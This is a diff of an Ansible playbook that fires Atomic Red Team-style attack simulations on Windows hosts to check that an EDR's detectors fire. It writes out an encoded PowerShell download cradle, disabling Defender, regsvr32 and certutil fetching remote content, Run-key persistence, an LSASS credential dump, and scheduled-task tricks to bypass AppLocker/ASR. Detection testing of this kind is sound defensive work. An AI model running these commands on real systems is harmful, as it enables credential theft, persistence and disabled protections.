@@ -2,14 +2,23 @@
 # =============================================================================
 # EDR Validation — Direct Attack Simulation Runner
 # =============================================================================
-# Fires raw PowerShell/cmd attack simulations that mirror Atomic Red Team
-# tests without the Invoke-AtomicRedTeam/powershell-yaml dependency chain.
+# Fires raw attack simulations that mirror Atomic Red Team tests without the
+# Invoke-AtomicRedTeam/powershell-yaml dependency chain.
 # Sysmon picks up the telemetry, the EDR sensor forwards it to the backend,
 # and Play 2 asserts each expected detector fired.
 #
 # Usage:
 #   ansible-playbook test_atomic_red_team.yml -i inventory.ini -e "target_hosts=192.168.100.161"
 #   ansible-playbook test_atomic_red_team.yml -i inventory.ini -e "propagation_delay=30"
+#
+# NOTES:
+#   - LOLBINs (regsvr32/rundll32/certutil/comsvcs) run via Scheduled Task so
+#     they execute as SYSTEM, bypassing WinRM AppLocker/ASR restrictions.
+#   - Set-MpPreference uses 1/0 instead of $true/$false to avoid Ansible/
+#     Jinja2 stripping the $ sign and passing the string "True"/"False".
+#   - T1027 uses Start-Process with single-quoted args so backticks are
+#     literal in the spawned process CommandLine (PS would expand them in
+#     a double-quoted string before calling CreateProcess).
 # =============================================================================
 
 # ---------------------------------------------------------------------------
@@ -25,78 +34,113 @@
   tasks:
 
     # ------------------------------------------------------------------
-    # T1059.001 — PowerShell encoded command (Suspicious Command-Line)
+    # T1059.001 — PowerShell encoded command
+    # Triggers: SuspiciousCommandLineDetector + ObfuscatedCommandLineDetector
+    # base64 = IEX (New-Object Net.WebClient).DownloadString('http://127.0.0.1')
     # ------------------------------------------------------------------
     - name: "T1059.001 — Encoded PowerShell execution"
       ansible.windows.win_shell: |
-        powershell -NonInteractive -NoProfile -ExecutionPolicy Bypass `
-          -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAJwApAA==
+        powershell -NonInteractive -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAJwApAA==
         exit 0
       ignore_errors: true
 
     # ------------------------------------------------------------------
-    # T1547.001 — Registry Run key persistence (Registry Persistence)
+    # T1547.001 — Registry Run key persistence
+    # Triggers: RegistryPersistenceDetector
     # ------------------------------------------------------------------
     - name: "T1547.001 — Add registry Run key"
       ansible.windows.win_shell: |
-        reg add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" `
-          /v EDRValidationTest /t REG_SZ /d "C:\Windows\System32\calc.exe" /f
+        reg add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v EDRValidationTest /t REG_SZ /d "C:\Windows\System32\calc.exe" /f
+        exit 0
       ignore_errors: true
 
     # ------------------------------------------------------------------
-    # T1562.001 — Disable Windows Defender (AV / Defender Tampering)
+    # T1562.001 — Disable Windows Defender
+    # Triggers: DefenderTamperingDetector
+    # NOTE: Call Set-MpPreference directly (no sub-powershell spawn) and
+    # use 1/0 not $true/$false — Ansible strips $ from $true in YAML blocks
+    # making PowerShell receive the string "True" instead of a boolean.
     # ------------------------------------------------------------------
     - name: "T1562.001 — Disable Defender real-time monitoring"
       ansible.windows.win_shell: |
-        powershell -NonInteractive -NoProfile -Command `
-          "Set-MpPreference -DisableRealtimeMonitoring $true"
-      ignore_errors: true
-
-    # ------------------------------------------------------------------
-    # T1218.010 — Regsvr32 with /i flag (LOLBIN Abuse Detector)
-    # ------------------------------------------------------------------
-    - name: "T1218.010 — Regsvr32 LOLBIN execution"
-      ansible.windows.win_shell: |
-        regsvr32 /s /u /i:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/T1218.010.sct scrobj.dll
+        Set-MpPreference -DisableRealtimeMonitoring 1
         exit 0
       ignore_errors: true
 
     # ------------------------------------------------------------------
-    # T1218.011 — Rundll32 with JavaScript (LOLBIN Abuse Detector)
+    # T1218.010 — Regsvr32 squiblydoo (LOLBIN)
+    # Triggers: LolbinDetector
+    # Runs via Scheduled Task (SYSTEM context) to bypass WinRM ASR/AppLocker.
     # ------------------------------------------------------------------
-    - name: "T1218.011 — Rundll32 LOLBIN execution"
+    - name: "T1218.010 — Regsvr32 LOLBIN via Scheduled Task"
       ansible.windows.win_shell: |
-        rundll32 vbscript:"\..\\mshtml\RunHTMLApplication "
+        $action = New-ScheduledTaskAction -Execute 'regsvr32.exe' `
+          -Argument '/s /u /i:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/T1218.010.sct scrobj.dll'
+        Register-ScheduledTask -TaskName 'EDRTest_Regsvr32' -Action $action -RunLevel Highest -Force | Out-Null
+        Start-ScheduledTask -TaskName 'EDRTest_Regsvr32'
+        Start-Sleep -Seconds 5
+        Unregister-ScheduledTask -TaskName 'EDRTest_Regsvr32' -Confirm:$false
         exit 0
       ignore_errors: true
 
     # ------------------------------------------------------------------
-    # T1105 — Certutil download cradle (LOLBIN Abuse Detector)
+    # T1218.011 — Rundll32 vbscript (LOLBIN)
+    # Triggers: LolbinDetector
     # ------------------------------------------------------------------
-    - name: "T1105 — Certutil file download"
+    - name: "T1218.011 — Rundll32 LOLBIN via Scheduled Task"
       ansible.windows.win_shell: |
-        certutil -urlcache -split -f http://192.168.100.53:8000/api/clients C:\Windows\Temp\edr_test_download.txt
+        $action = New-ScheduledTaskAction -Execute 'rundll32.exe' `
+          -Argument 'vbscript:\"\..\mshtml,RunHTMLApplication \"'
+        Register-ScheduledTask -TaskName 'EDRTest_Rundll32' -Action $action -RunLevel Highest -Force | Out-Null
+        Start-ScheduledTask -TaskName 'EDRTest_Rundll32'
+        Start-Sleep -Seconds 5
+        Unregister-ScheduledTask -TaskName 'EDRTest_Rundll32' -Confirm:$false
         exit 0
       ignore_errors: true
 
     # ------------------------------------------------------------------
-    # T1003.001 — LSASS process access (LSASS Access / Credential Dump)
-    # Uses comsvcs MiniDump via rundll32 — standard Sysmon EID 10 trigger
+    # T1105 — Certutil download cradle (LOLBIN)
+    # Triggers: LolbinDetector
     # ------------------------------------------------------------------
-    - name: "T1003.001 — LSASS MiniDump via comsvcs"
+    - name: "T1105 — Certutil download via Scheduled Task"
       ansible.windows.win_shell: |
-        $lsass = (Get-Process lsass).Id
-        rundll32 C:\Windows\System32\comsvcs.dll MiniDump $lsass C:\Windows\Temp\edr_lsass_test.dmp full
+        $action = New-ScheduledTaskAction -Execute 'certutil.exe' `
+          -Argument '-urlcache -split -f http://192.168.100.53:8000/api/clients C:\Windows\Temp\edr_test_download.txt'
+        Register-ScheduledTask -TaskName 'EDRTest_Certutil' -Action $action -RunLevel Highest -Force | Out-Null
+        Start-ScheduledTask -TaskName 'EDRTest_Certutil'
+        Start-Sleep -Seconds 5
+        Unregister-ScheduledTask -TaskName 'EDRTest_Certutil' -Confirm:$false
         exit 0
       ignore_errors: true
 
     # ------------------------------------------------------------------
-    # T1027 — Obfuscated command line (Obfuscated Command-Line)
-    # Caret obfuscation + base64 blob — matches both detector patterns
+    # T1003.001 — LSASS dump via comsvcs MiniDump (Credential Dump)
+    # Triggers: LsassDumpDetector (Sysmon EID 10 ProcessAccess on lsass)
     # ------------------------------------------------------------------
-    - name: "T1027 — Obfuscated command line"
+    - name: "T1003.001 — LSASS MiniDump via Scheduled Task"
       ansible.windows.win_shell: |
-        cmd /c "p^o^w^e^r^s^h^e^l^l -NonInteractive -NoProfile -Command Write-Output AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+        $lsassId = (Get-Process lsass -ErrorAction SilentlyContinue).Id
+        if ($lsassId) {
+          $action = New-ScheduledTaskAction -Execute 'rundll32.exe' `
+            -Argument "C:\Windows\System32\comsvcs.dll MiniDump $lsassId C:\Windows\Temp\edr_lsass_test.dmp full"
+          Register-ScheduledTask -TaskName 'EDRTest_LSASS' -Action $action -RunLevel Highest -Force | Out-Null
+          Start-ScheduledTask -TaskName 'EDRTest_LSASS'
+          Start-Sleep -Seconds 5
+          Unregister-ScheduledTask -TaskName 'EDRTest_LSASS' -Confirm:$false
+        }
+        exit 0
+      ignore_errors: true
+
+    # ------------------------------------------------------------------
+    # T1027 — Obfuscated command line (backtick obfuscation)
+    # Triggers: ObfuscatedCommandLineDetector (_TICK_RE: 4+ `<letter> pairs)
+    # Uses Start-Process with single-quoted args so backticks are LITERAL
+    # in the spawned powershell.exe CommandLine as seen by Sysmon EID 1.
+    # (In a double-quoted PS string, `w → w before CreateProcess is called.)
+    # ------------------------------------------------------------------
+    - name: "T1027 — Backtick-obfuscated PowerShell invocation"
+      ansible.windows.win_shell: |
+        Start-Process powershell -ArgumentList '-NonInteractive', '-NoProfile', '-Command', 'G`e`t`-`P`r`o`c`e`s`s | Select-Object -First 1' -Wait -NoNewWindow -ErrorAction SilentlyContinue
         exit 0
       ignore_errors: true
 
@@ -118,14 +162,19 @@
 
     - name: "Cleanup — Re-enable Defender real-time monitoring"
       ansible.windows.win_shell: |
-        powershell -NonInteractive -NoProfile -Command `
-          "Set-MpPreference -DisableRealtimeMonitoring $false"
+        Set-MpPreference -DisableRealtimeMonitoring 0
+        exit 0
       ignore_errors: true
 
     - name: "Cleanup — Remove temp files"
       ansible.windows.win_shell: |
-        Remove-Item C:\Windows\Temp\edr_test_download.txt -Force -ErrorAction SilentlyContinue
-        Remove-Item C:\Windows\Temp\edr_lsass_test.dmp    -Force -ErrorAction SilentlyContinue
+        if (Test-Path 'C:\Windows\Temp\edr_test_download.txt') {
+          Remove-Item 'C:\Windows\Temp\edr_test_download.txt' -Force
+        }
+        if (Test-Path 'C:\Windows\Temp\edr_lsass_test.dmp') {
+          Remove-Item 'C:\Windows\Temp\edr_lsass_test.dmp' -Force
+        }
+        exit 0
       ignore_errors: true
 
 
@@ -143,6 +192,8 @@
     expected_detections:
       - technique: "T1059.001"
         detector:  "Suspicious Command-Line"
+      - technique: "T1059.001"
+        detector:  "Obfuscated Command-Line"
       - technique: "T1547.001"
         detector:  "Registry Persistence"
       - technique: "T1562.001"
@@ -177,13 +228,10 @@
             python main.py &
 
           Then re-run:
-            ansible-playbook test_atomic_red_team.yml -i inventory.ini --start-at-task="Check EDR backend is reachable"
+            ansible-playbook test_atomic_red_team.yml -i inventory.ini \
+              --start-at-task="Check EDR backend is reachable"
           ============================================================
       when: backend_check.rc != 0
-
-    - name: Compute look-back timestamp (last 20 minutes)
-      ansible.builtin.set_fact:
-        from_ts: "{{ '%Y-%m-%dT%H:%M:%S' | strftime(ansible_date_time.epoch | int - 1200) }}"
 
     - name: Query recent alerts from EDR backend
       ansible.builtin.command:
@@ -206,7 +254,7 @@
         fail_msg:    "FAIL  {{ item.technique }}  →  {{ item.detector }} did not fire"
       loop: "{{ expected_detections }}"
       loop_control:
-        label: "{{ item.technique }}"
+        label: "{{ item.technique }} / {{ item.detector }}"
       register: detection_results
       ignore_errors: true
 
